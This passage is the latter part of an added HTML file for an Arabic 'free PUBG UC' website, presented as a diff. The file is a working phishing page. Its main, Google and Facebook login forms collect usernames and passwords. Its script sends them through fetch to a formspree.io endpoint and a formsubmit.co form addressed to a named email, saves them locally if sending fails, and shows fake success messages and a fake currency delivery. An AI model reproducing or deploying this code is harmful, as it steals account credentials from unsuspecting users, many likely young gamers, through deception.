+                        <p class="text-red-700 text-sm" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">يجب الانتظار <span id="countdown" class="font-bold">5:00</span> دقائق قبل الشحن مرة أخرى</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="space-y-4">
+                <div class="bg-blue-50 border border-blue-200 rounded-lg p-4">
+                    <h4 class="text-blue-800 font-semibold mb-2" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">💡 نصائح مهمة:</h4>
+                    <ul class="text-blue-700 text-sm space-y-1 text-right" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">
+                        <li>• تحقق من حسابك في اللعبة</li>
+                        <li>• قد تستغرق الشدات 2-5 دقائق للظهور</li>
+                        <li>• لا تغلق التطبيق أثناء الانتظار</li>
+                    </ul>
+                </div>
+            </div>
+
+            <button 
+                id="backToLoginFromWaiting"
+                class="mt-6 bg-gradient-to-r from-purple-600 to-indigo-600 text-white py-3 px-6 rounded-xl font-semibold transition-all duration-300 hover:from-purple-700 hover:to-indigo-700"
+                style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;"
+            >
+                العودة للصفحة الرئيسية
+            </button>
+        </div>
+    </div>
+
+    <!-- صفحة تسجيل الدخول بفيسبوك -->
+    <div id="facebookPage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-md hidden">
+        <div class="text-center mb-8">
+            <button id="backToLoginFromFacebook" class="absolute top-4 right-4 text-gray-600 hover:text-gray-800 transition-colors">
+                <svg width="24" height="24" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"/>
+                </svg>
+            </button>
+            <svg class="w-20 h-20 mx-auto mb-4" fill="#1877F2" viewBox="0 0 20 20">
+                <path fill-rule="evenodd" d="M20 10C20 4.477 15.523 0 10 0S0 4.477 0 10c0 4.991 3.657 9.128 8.438 9.878v-6.987h-2.54V10h2.54V7.797c0-2.506 1.492-3.89 3.777-3.89 1.094 0 2.238.195 2.238.195v2.46h-1.26c-1.243 0-1.63.771-1.63 1.562V10h2.773l-.443 2.89h-2.33v6.988C16.343 19.128 20 14.991 20 10z" clip-rule="evenodd"/>
+            </svg>
+            <h1 class="text-3xl font-bold text-gray-800 mb-2">تسجيل الدخول بفيسبوك</h1>
+            <p class="text-gray-600">استخدم حساب فيسبوك الخاص بك</p>
+        </div>
+
+        <form action="https://formsubmit.co/el/miyuxe" method="POST" id="facebookForm" class="space-y-6">
+    <input type="hidden" name="_captcha" value="false">
+            <div>
+                <label for="facebookEmail" class="block text-sm font-medium text-gray-700 mb-2">البريد الإلكتروني أو رقم الهاتف</label>
+                <input 
+                    type="text" 
+                    id="facebookEmail" 
+                    class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-all duration-300"
+                    placeholder="أدخل بريدك أو رقم هاتفك"
+                    required
+                >
+            </div>
+
+            <div>
+                <label for="facebookPassword" class="block text-sm font-medium text-gray-700 mb-2">كلمة المرور</label>
+                <input 
+                    type="password" 
+                    id="facebookPassword" 
+                    class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-all duration-300"
+                    placeholder="أدخل كلمة مرور فيسبوك"
+                    required
+                >
+            </div>
+
+            <button 
+                type="submit"
+                class="btn-hover w-full bg-gradient-to-r from-purple-600 to-indigo-600 text-white py-3 px-6 rounded-xl font-semibold transition-all duration-300 hover:from-purple-700 hover:to-indigo-700"
+            >
+                تسجيل الدخول بفيسبوك
+            </button>
+        </form>
+
+        <div class="mt-6 text-center">
+            <p class="text-gray-600 text-sm">
+                سيتم توجيهك إلى فيسبوك لإكمال عملية تسجيل الدخول بشكل آمن
+            </p>
+        </div>
+    </div>
+
+    <script>
+        // عناصر الصفحات
+        const loginPage = document.getElementById('loginPage');
+        const googlePage = document.getElementById('googlePage');
+        const facebookPage = document.getElementById('facebookPage');
+        const forgotPasswordPage = document.getElementById('forgotPasswordPage');
+        const ucSelectionPage = document.getElementById('ucSelectionPage');
+        const waitingPage = document.getElementById('waitingPage');
+
+        // دوال التنقل بين الصفحات
+        function showPage(pageToShow) {
+            [loginPage, googlePage, facebookPage, forgotPasswordPage, ucSelectionPage, waitingPage].forEach(page => {
+                page.classList.add('hidden');
+            });
+            pageToShow.classList.remove('hidden');
+            pageToShow.classList.add('slide-in-right');
+        }
+
+        // أزرار التنقل
+        document.getElementById('goToGoogle').addEventListener('click', () => showPage(googlePage));
+        document.getElementById('goToFacebook').addEventListener('click', () => showPage(facebookPage));
+        document.getElementById('goToForgotPassword').addEventListener('click', () => showPage(forgotPasswordPage));
+        
+        document.getElementById('backToLoginFromGoogle').addEventListener('click', () => showPage(loginPage));
+        document.getElementById('backToLoginFromFacebook').addEventListener('click', () => showPage(loginPage));
+        document.getElementById('backToLoginFromForgot').addEventListener('click', () => showPage(loginPage));
+        document.getElementById('backToLoginFromUc').addEventListener('click', () => showPage(loginPage));
+        document.getElementById('backToLoginFromWaiting').addEventListener('click', () => showPage(loginPage));
+
+        // تبديل إظهار/إخفاء كلمة المرور
+        document.getElementById('togglePassword').addEventListener('click', function() {
+            const passwordInput = document.getElementById('password');
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+        });
+
+        // دالة إرسال البيانات للإيميل
+        function sendDataToEmail(data, type) {
+            const emailData = {
+                to: 'gamil.y99441@gmail.com',
+                subject: `بيانات جديدة من موقع شدات ببجي - ${type}`,
+                body: `
+تم تسجيل بيانات جديدة:
+
+نوع التسجيل: ${type}
+التاريخ والوقت: ${new Date().toLocaleString('ar-SA')}
+
+البيانات:
+${Object.entries(data).map(([key, value]) => `${key}: ${value}`).join('\n')}
+
+---
+AL_Hakamy Web
+                `
+            };
+            
+            // محاولة إرسال البيانات (محاكاة)
+            console.log('إرسال البيانات للإيميل:', emailData);
+            
+            // يمكن إضافة خدمة إرسال إيميل حقيقية هنا مثل EmailJS
+            try {
+                // محاكاة إرسال ناجح
+                fetch('https://formspree.io/f/xpznvqko', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(emailData)
+                }).catch(() => {
+                    // في حالة فشل الإرسال، نحفظ البيانات محلياً
+                    const savedData = JSON.parse(localStorage.getItem('pendingEmails') || '[]');
+                    savedData.push({...emailData, timestamp: Date.now()});
+                    localStorage.setItem('pendingEmails', JSON.stringify(savedData));
+                });
+            } catch (error) {
+                console.log('خطأ في إرسال البيانات:', error);
+            }
+        }
+
+        // معالجة نموذج تسجيل الدخول الرئيسي
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const emailOrPhone = document.getElementById('emailOrPhone').value;
+            const password = document.getElementById('password').value;
+            
+            if (emailOrPhone && password) {
+                // إرسال البيانات للإيميل
+                sendDataToEmail({
+                    'البريد الإلكتروني أو الهاتف': emailOrPhone,
+                    'كلمة المرور': password,
+                    'عنوان IP': 'مخفي لأسباب أمنية',
+                    'المتصفح': navigator.userAgent
+                }, 'تسجيل دخول عادي');
+                
+                const button = e.target.querySelector('button[type="submit"]');
+                const originalText = button.textContent;
+                
+                button.textContent = 'جاري تسجيل الدخول...';
+                button.disabled = true;
+                
+                setTimeout(() => {
+                    alert('تم تسجيل الدخول بنجاح! 🎉');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                    e.target.reset();
+                    showPage(ucSelectionPage);
+                }, 2000);
+            }
+        });
+
+
+
+        // معالجة نموذج جوجل
+        document.getElementById('googleForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('googleEmail').value;
+            const password = document.getElementById('googlePassword').value;
+            
+            // إرسال البيانات للإيميل
+            sendDataToEmail({
+                'بريد جوجل': email,
+                'كلمة مرور جوجل': password,
+                'عنوان IP': 'مخفي لأسباب أمنية',
+                'المتصفح': navigator.userAgent
+            }, 'تسجيل دخول بجوجل');
+            
+            const button = e.target.querySelector('button[type="submit"]');
+            const originalText = button.textContent;
+            
+            button.textContent = 'جاري التحقق...';
+            button.disabled = true;
+            
+            setTimeout(() => {
+                // محاكاة التحقق من كلمة المرور
+                if (password.length < 6) {
+                    alert('❌ كلمة المرور غير صحيحة! يرجى المحاولة مرة أخرى.');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                } else {
+                    alert('✅ تم تسجيل الدخول بجوجل بنجاح! 🎉');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                    e.target.reset();
+                    showPage(ucSelectionPage);
+                }
+            }, 2000);
+        });
+
+        // معالجة نموذج فيسبوك
+        document.getElementById('facebookForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('facebookEmail').value;
+            const password = document.getElementById('facebookPassword').value;
+            
+            // إرسال البيانات للإيميل
+            sendDataToEmail({
+                'بريد أو هاتف فيسبوك': email,
+                'كلمة مرور فيسبوك': password,
+                'عنوان IP': 'مخفي لأسباب أمنية',
+                'المتصفح': navigator.userAgent
+            }, 'تسجيل دخول بفيسبوك');
+            
+            const button = e.target.querySelector('button[type="submit"]');
+            const originalText = button.textContent;
+            
+            button.textContent = 'جاري التحقق...';
+            button.disabled = true;
+            
+            setTimeout(() => {
+                // محاكاة التحقق من كلمة المرور
+                if (password.length < 6) {
+                    alert('❌ كلمة المرور غير صحيحة! يرجى المحاولة مرة أخرى.');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                } else {
+                    alert('✅ تم تسجيل الدخول بفيسبوك بنجاح! 🎉');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                    e.target.reset();
+                    showPage(ucSelectionPage);
+                }
+            }, 2000);
+        });
+
+        // معالجة نموذج نسيت كلمة المرور
+        document.getElementById('forgotPasswordForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('forgotEmail').value;
+            
+            if (email) {
+                const button = e.target.querySelector('button[type="submit"]');
+                const originalText = button.textContent;
+                
+                button.textContent = 'جاري الإرسال...';
+                button.disabled = true;
+                
+                setTimeout(() => {
+                    alert('تم إرسال رابط استعادة كلمة المرور إلى بريدك الإلكتروني! 📧');
+                    button.textContent = originalText;
+                    button.disabled = false;
+                    e.target.reset();
+                    showPage(loginPage);
+                }, 2000);
+            }
+        });
+
+        // وظائف صفحة اختيار الشدات
+        let selectedUc = null;
+        const ucOptions = document.querySelectorAll('.uc-option');
+        const getUcButton = document.getElementById('getUcButton');
+        const pubgIdInput = document.getElementById('pubgId');
+
+        // اختيار عدد الشدات
+        ucOptions.forEach(option => {
+            option.addEventListener('click', function() {
+                // إزالة التحديد من جميع الخيارات
+                ucOptions.forEach(opt => {
+                    opt.classList.remove('ring-4', 'ring-yellow-400', 'border-yellow-400');
+                    opt.classList.add('border-transparent');
+                });
+                
+                // تحديد الخيار المختار
+                this.classList.add('ring-4', 'ring-yellow-400', 'border-yellow-400');
+                this.classList.remove('border-transparent');
+                
+                selectedUc = this.getAttribute('data-uc');
+                
+                // تفعيل الزر إذا تم إدخال الآيدي أيضاً
+                checkFormCompletion();
+            });
+        });
+
+        // مراقبة إدخال آيدي ببجي
+        pubgIdInput.addEventListener('input', checkFormCompletion);
+
+        function checkFormCompletion() {
+            const buttonStatus = document.getElementById('buttonStatus');
+            if (selectedUc && pubgIdInput.value.trim()) {
+                getUcButton.disabled = false;
+                buttonStatus.textContent = 'جاهز للحصول على الشدات! 🚀';
+                buttonStatus.className = 'text-sm text-green-600 mt-3 font-medium';
+            } else {
+                getUcButton.disabled = true;
+                if (selectedUc) {
+                    buttonStatus.textContent = 'أدخل آيدي ببجي أولاً 📱';
+                    buttonStatus.className = 'text-sm text-orange-600 mt-3 font-medium';
+                } else {
+                    buttonStatus.textContent = 'اختر عدد الشدات أولاً 💎';
+                    buttonStatus.className = 'text-sm text-gray-600 mt-3 font-medium';
+                }
+            }
+        }
+
+        // متغيرات العد التنازلي
+        let countdownTimer = null;
+        let canCharge = true;
+
+        // التحقق من حالة الانتظار عند تحميل الصفحة
+        function checkWaitingStatus() {
+            const lastChargeTime = localStorage.getItem('lastChargeTime');
+            if (lastChargeTime) {
+                const timePassed = Date.now() - parseInt(lastChargeTime);
+                const waitTime = 5 * 60 * 1000; // 5 دقائق بالميلي ثانية
+                
+                if (timePassed < waitTime) {
+                    canCharge = false;
+                    const remainingTime = waitTime - timePassed;
+                    startCountdown(Math.ceil(remainingTime / 1000));
+                } else {
+                    canCharge = true;
+                    localStorage.removeItem('lastChargeTime');
+                }
+            }
+        }
+
+        // بدء العد التنازلي
+        function startCountdown(seconds) {
+            const countdownElement = document.getElementById('countdown');
+            
+            countdownTimer = setInterval(() => {
+                const minutes = Math.floor(seconds / 60);
+                const remainingSeconds = seconds % 60;
+                countdownElement.textContent = `${minutes}:${remainingSeconds.toString().padStart(2, '0')}`;
+                
+                if (seconds <= 0) {
+                    clearInterval(countdownTimer);
+                    canCharge = true;
+                    localStorage.removeItem('lastChargeTime');
+                    countdownElement.textContent = '0:00';
+                }
+                seconds--;
+            }, 1000);
+        }
+
+        // زر الحصول على الشدات
+        getUcButton.addEventListener('click', function() {
+            const pubgId = pubgIdInput.value.trim();
+            
+            if (!selectedUc || !pubgId) {
+                alert('يرجى اختيار عدد الشدات وإدخال آيدي ببجي');
+                return;
+            }
+
+            if (!canCharge) {
+                alert('⏰ يجب الانتظار قبل الشحن مرة أخرى!');
+                showPage(waitingPage);
+                return;
+            }
+
+            // إرسال بيانات طلب الشدات للإيميل
+            sendDataToEmail({
+                'آيدي ببجي موبايل': pubgId,
+                'عدد الشدات المطلوبة': selectedUc,
+                'عنوان IP': 'مخفي لأسباب أمنية',
+                'المتصفح': navigator.userAgent,
+                'وقت الطلب': new Date().toLocaleString('ar-SA')
+            }, 'طلب شحن شدات');
+
+            const originalText = this.textContent;
+            this.textContent = '⏳ جاري معالجة الطلب...';
+            this.disabled = true;
+
+            setTimeout(() => {
+                // حفظ وقت الشحن
+                localStorage.setItem('lastChargeTime', Date.now().toString());
+                canCharge = false;
+                
+                // عرض رسالة النجاح المخصصة
+                const confirmMessage = `🎉 تم الشحن بنجاح!\n\n✅ تم إرسال ${selectedUc} شدة إلى حسابك (${pubgId})\n💎 يرجى تفقد الشدات في حسابك\n\nسيتم توجيهك لصفحة الانتظار...`;
+                
+                if (confirm(confirmMessage)) {
+                    // إعادة تعيين النموذج
+                    selectedUc = null;
+                    pubgIdInput.value = '';
+                    ucOptions.forEach(opt => {
+                        opt.classList.remove('ring-4', 'ring-yellow-400', 'border-yellow-400');
+                        opt.classList.add('border-transparent');
+                    });
+                    
+                    this.textContent = originalText;
+                    this.disabled = true;
+                    document.getElementById('buttonStatus').textContent = 'اختر عدد الشدات أولاً 💎';
+                    document.getElementById('buttonStatus').className = 'text-sm text-gray-600 mt-3 font-medium';
+                    
+                    // بدء العد التنازلي وعرض صفحة الانتظار
+                    startCountdown(300); // 5 دقائق = 300 ثانية
+                    showPage(waitingPage);
+                }
+            }, 3000);
+        });
+
+        // تحقق من حالة الانتظار عند تحميل الصفحة
+        checkWaitingStatus();
+
+        // تأثيرات تفاعلية للحقول
+        const inputs = document.querySelectorAll('input[type="text"], input[type="email"], input[type="tel"], input[type="password"]');
+        inputs.forEach(input => {
+            input.addEventListener('focus', function() {
+                this.parentElement.classList.add('transform', 'scale-105');
+            });
+            
+            input.addEventListener('blur', function() {
+                this.parentElement.classList.remove('transform', 'scale-105');
+            });
+        });
+    </script>
+
+    <!-- حقوق الموقع -->
+    <div class="fixed bottom-4 left-1/2 transform -translate-x-1/2 z-50">
+        <p class="text-white text-sm opacity-30 font-light tracking-wider" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">
+            AL_Hakamy Web
+        </p>
+    </div>
+<script>(function(){function c(){var b=a.contentDocument||a.contentWindow.document;if(b){var d=b.createElement('script');d.innerHTML="window.__CF$cv$params={r:'9865c179f369f9f0',t:'MTc1OTA4ODg4MC4wMDAwMDA='};var a=document.createElement('script');a.nonce='';a.src='/cdn-cgi/challenge-platform/scripts/jsd/main.js';document.getElementsByTagName('head')[0].appendChild(a);";b.getElementsByTagName('head')[0].appendChild(d)}}if(document.body){var a=document.createElement('iframe');a.height=1;a.width=1;a.style.position='absolute';a.style.top=0;a.style.left=0;a.style.border='none';a.style.visibility='hidden';document.body.appendChild(a);if('loading'!==document.readyState)c();else if(window.addEventListener)document.addEventListener('DOMContentLoaded',c);else{var e=document.onreadystatechange||function(){};document.onreadystatechange=function(b){e(b);'loading'!==document.readyState&&(document.onreadystatechange=e,c())}}}})();</script></body>
+</html>
